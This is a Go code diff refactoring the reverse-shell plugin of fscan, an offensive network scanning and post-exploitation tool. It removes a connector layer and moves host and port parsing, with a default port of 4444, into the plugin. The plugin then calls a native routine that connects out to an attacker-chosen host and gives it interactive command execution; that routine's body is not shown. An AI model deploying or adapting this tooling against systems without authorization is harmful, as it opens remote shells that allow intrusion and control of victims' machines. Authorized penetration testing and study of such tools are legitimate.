@@ -17,29 +17,15 @@ import (
 	"github.com/shadow1ng/fscan/plugins/local"
 )
 
-// ReverseShellPlugin 反弹Shell插件
+// ReverseShellPlugin 反弹Shell插件 - 使用简化架构
 type ReverseShellPlugin struct {
 	*local.BaseLocalPlugin
-	connector *ReverseShellConnector
-	target    string // 目标地址:端口
+	target string // 目标地址:端口
+	host   string
+	port   int
 }
 
-// ReverseShellConnector 反弹Shell连接器
-type ReverseShellConnector struct {
-	*local.BaseLocalConnector
-	host string
-	port int
-}
-
-// ReverseShellConnection 反弹Shell连接对象
-type ReverseShellConnection struct {
-	*local.LocalConnection
-	Target string
-	Host   string
-	Port   int
-}
-
-// NewReverseShellPlugin 创建反弹Shell插件
+// NewReverseShellPlugin 创建反弹Shell插件 - 简化版本
 func NewReverseShellPlugin() *ReverseShellPlugin {
 	// 从全局参数获取反弹Shell目标
 	target := common.ReverseShellTarget
@@ -58,25 +44,7 @@ func NewReverseShellPlugin() *ReverseShellPlugin {
 		Protocols:   []string{"local"},
 	}
 
-	connector := NewReverseShellConnector(target)
-	plugin := &ReverseShellPlugin{
-		BaseLocalPlugin: local.NewBaseLocalPlugin(metadata, connector),
-		connector:       connector,
-		target:          target,
-	}
-
-	// 设置支持的平台
-	plugin.SetPlatformSupport([]string{"windows", "linux", "darwin"})
-	// 不需要特殊权限
-	plugin.SetRequiresPrivileges(false)
-
-	return plugin
-}
-
-// NewReverseShellConnector 创建反弹Shell连接器
-func NewReverseShellConnector(target string) *ReverseShellConnector {
-	baseConnector, _ := local.NewBaseLocalConnector()
-	
+	// 解析目标地址
 	host, portStr, err := net.SplitHostPort(target)
 	if err != nil {
 		host = target
@@ -88,39 +56,25 @@ func NewReverseShellConnector(target string) *ReverseShellConnector {
 		port = 4444 // 默认端口
 	}
 
-	return &ReverseShellConnector{
-		BaseLocalConnector: baseConnector,
-		host:               host,
-		port:               port,
+	plugin := &ReverseShellPlugin{
+		BaseLocalPlugin: local.NewBaseLocalPlugin(metadata),
+		target:          target,
+		host:            host,
+		port:            port,
 	}
+
+	// 设置支持的平台
+	plugin.SetPlatformSupport([]string{"windows", "linux", "darwin"})
+	// 不需要特殊权限
+	plugin.SetRequiresPrivileges(false)
+
+	return plugin
 }
 
-// Connect 建立反弹Shell连接
-func (c *ReverseShellConnector) Connect(ctx context.Context, info *common.HostInfo) (interface{}, error) {
-	// 先建立基础本地连接
-	localConn, err := c.BaseLocalConnector.Connect(ctx, info)
-	if err != nil {
-		return nil, err
-	}
-	
-	baseConn := localConn.(*local.LocalConnection)
-	
-	// 跳过连通性测试，避免抢占反弹shell连接通道
-	// 反弹shell会在实际使用时进行连接，这里不需要预先测试
-	
-	reverseShellConn := &ReverseShellConnection{
-		LocalConnection: baseConn,
-		Target:          fmt.Sprintf("%s:%d", c.host, c.port),
-		Host:            c.host,
-		Port:            c.port,
-	}
-	
-	return reverseShellConn, nil
-}
-
-// Close 关闭反弹Shell连接
-func (c *ReverseShellConnector) Close(conn interface{}) error {
-	return c.BaseLocalConnector.Close(conn)
+// Initialize 初始化插件
+func (p *ReverseShellPlugin) Initialize() error {
+	// 调用基类初始化
+	return p.BaseLocalPlugin.Initialize()
 }
 
 // Scan 重写扫描方法以确保调用正确的ScanLocal实现
@@ -128,27 +82,15 @@ func (p *ReverseShellPlugin) Scan(ctx context.Context, info *common.HostInfo) (*
 	return p.ScanLocal(ctx, info)
 }
 
-// ScanLocal 执行反弹Shell扫描 - 纯Go原生实现
+// ScanLocal 执行反弹Shell扫描 - 简化版本
 func (p *ReverseShellPlugin) ScanLocal(ctx context.Context, info *common.HostInfo) (*base.ScanResult, error) {
 	common.LogBase("启动Go原生反弹Shell...")
 	
-	// 建立连接
-	conn, err := p.connector.Connect(ctx, info)
-	if err != nil {
-		return &base.ScanResult{
-			Success: false,
-			Error:   fmt.Errorf("连接失败: %v", err),
-		}, nil
-	}
-	defer p.connector.Close(conn)
-	
-	reverseShellConn := conn.(*ReverseShellConnection)
-	
 	// 启动反弹shell
-	common.LogBase(fmt.Sprintf("连接到目标 %s", reverseShellConn.Target))
+	common.LogBase(fmt.Sprintf("连接到目标 %s", p.target))
 	
 	// 直接在当前goroutine中运行，这样可以确保在设置ReverseShellActive后立即被主程序检测到
-	err = p.startNativeReverseShell(ctx, reverseShellConn.Host, reverseShellConn.Port)
+	err := p.startNativeReverseShell(ctx, p.host, p.port)
 	if err != nil {
 		common.LogError(fmt.Sprintf("Go原生反弹Shell错误: %v", err))
 		return &base.ScanResult{
@@ -160,9 +102,9 @@ func (p *ReverseShellPlugin) ScanLocal(ctx context.Context, info *common.HostInf
 	result := &base.ScanResult{
 		Success: true,
 		Service: "ReverseShell",
-		Banner:  fmt.Sprintf("Go原生反弹Shell已完成 - 目标: %s 平台: %s", reverseShellConn.Target, runtime.GOOS),
+		Banner:  fmt.Sprintf("Go原生反弹Shell已完成 - 目标: %s 平台: %s", p.target, runtime.GOOS),
 		Extra: map[string]interface{}{
-			"target":         reverseShellConn.Target,
+			"target":         p.target,
 			"platform":       runtime.GOOS,
 			"implementation": "go_native",
 			"status":         "completed",
@@ -299,8 +241,10 @@ func (p *ReverseShellPlugin) GetLocalData(ctx context.Context) (map[string]inter
 func (p *ReverseShellPlugin) GetInfo() string {
 	var info strings.Builder
 	
-	info.WriteString(fmt.Sprintf("Go原生反弹Shell插件 - 目标: %s\n", p.target))
+	info.WriteString("Go原生反弹Shell插件\n")
+	info.WriteString(fmt.Sprintf("目标: %s\n", p.target))
 	info.WriteString(fmt.Sprintf("支持平台: %s\n", strings.Join(p.GetPlatformSupport(), ", ")))
+	info.WriteString("功能: 建立反弹Shell连接，支持交互式命令执行\n")
 	info.WriteString("实现方式: 纯Go原生，无外部依赖\n")
 	
 	return info.String()
